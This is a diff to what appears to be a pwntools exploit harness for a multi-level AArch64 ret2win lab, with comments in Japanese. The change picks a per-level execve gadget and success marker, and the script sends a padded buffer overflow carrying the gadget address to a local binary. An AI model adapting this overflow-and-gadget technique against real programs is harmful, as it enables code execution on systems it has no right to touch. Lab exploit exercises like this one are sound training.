@@ -70,9 +70,12 @@ def _run_simple(level: int) -> bool:
         print(out[-300:])
         return "PWNED_RET2WIN_AARCH64" in out
 
-    win = elf.symbols["gadget_exec_cmd"]
+    # 段階ごとの execve ガジェット（固有マーカーを出す）。無い段階は共通のもの。
+    per_stage = f"gadget_exec_cmd_lv{level}" in elf.symbols
+    win = elf.symbols[f"gadget_exec_cmd_lv{level}"] if per_stage else elf.symbols["gadget_exec_cmd"]
+    marker = f"PWNED_AARCH64_LV{level}" if per_stage else "PWNED_AARCH64"
     raw = p64(win)
-    log.info(f"gadget_exec_cmd = {win:#x}")
+    log.info(f"gadget_exec_cmd = {win:#x} (marker={marker})")
 
     io = process(f"./{binary}", aslr=use_aslr)
     io.sendline(b"A" * OFFSET + raw)
@@ -91,4 +94,4 @@ def _run_simple(level: int) -> bool:
         log.failure("ガジェットのアドレスに空白バイトが入っている")
         return False
     print(out[-300:])
-    return "PWNED_AARCH64" in out
+    return marker in out
